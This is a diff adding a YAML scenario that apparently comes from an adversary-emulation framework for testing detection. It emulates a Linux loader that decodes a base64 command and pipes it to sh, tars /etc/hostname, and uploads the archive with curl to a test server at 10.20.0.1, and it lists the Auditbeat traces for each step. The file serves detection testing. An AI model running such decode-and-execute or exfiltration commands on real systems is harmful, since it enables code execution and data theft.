@@ -1,0 +1,30 @@
+name: A loader that collects and sends files
+uuid: 00000000-0000-4000-8000-0000000000a2
+kind: malware
+surface: ["OS::Linux"]
+procedures:
+  - name: Decode a script and pipe it to a shell
+    uuid: 00000000-0000-4000-8000-0000000000b4
+    steps:
+      - action: Decodes a harmless command and runs it with sh
+        command: echo aWQgPiAvZGV2L251bGw= | base64 -d | sh
+        traces:
+          - {log: "Auditbeat::executed", find: "process.name:base64"}
+    cleanup: none
+  - name: Pack files for exfiltration
+    uuid: 00000000-0000-4000-8000-0000000000b5
+    steps:
+      - action: Packs /etc/hostname with tar
+        command: tar czf {{run}}.tgz /etc/hostname
+        traces:
+          - {log: "Auditbeat::executed", find: "process.name:tar"}
+    cleanup: rm -f *.tgz
+  - name: Send the archive over HTTP
+    uuid: 00000000-0000-4000-8000-0000000000b6
+    steps:
+      - action: Uploads the archive with curl to a server that refuses it
+        command: curl -s -o /dev/null -T "$(ls *.tgz)" http://10.20.0.1:8080/{{run}}
+        traces:
+          - {log: "Auditbeat::executed", find: "process.name:curl"}
+          - {log: "Auditbeat::connected-to", find: "event.action:connected-to AND destination.port:8080"}
+    cleanup: none
